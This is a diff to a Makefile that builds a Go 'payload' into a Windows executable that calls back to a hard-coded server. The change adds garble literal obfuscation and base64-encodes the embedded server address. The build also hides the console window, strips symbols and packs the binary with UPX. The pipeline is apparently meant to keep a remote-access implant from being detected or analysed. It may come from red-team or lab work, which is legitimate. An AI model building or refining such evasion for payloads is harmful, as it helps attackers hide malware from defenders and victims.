@@ -1,4 +1,6 @@
 SERVER ?= 192.168.204.128
+GARBLE ?= garble
+GARBLE_FLAGS ?= -literals -tiny
 
 .PHONY: all payload server test clean
 
@@ -11,7 +13,7 @@ test:
 
 payload:
 	mkdir -p dist
-	GOOS=windows GOARCH=amd64 go build -trimpath -ldflags "-s -w -H windowsgui -X main.defaultServer=$(SERVER)" -o dist/test.exe ./payload
+	GOOS=windows GOARCH=amd64 $(GARBLE) $(GARBLE_FLAGS) build -trimpath -ldflags "-s -w -H windowsgui -X main.defaultServer=$$(printf %s '$(SERVER)' | base64 -w0)" -o dist/test.exe ./payload
 	upx --best --lzma dist/test.exe
 
 server:
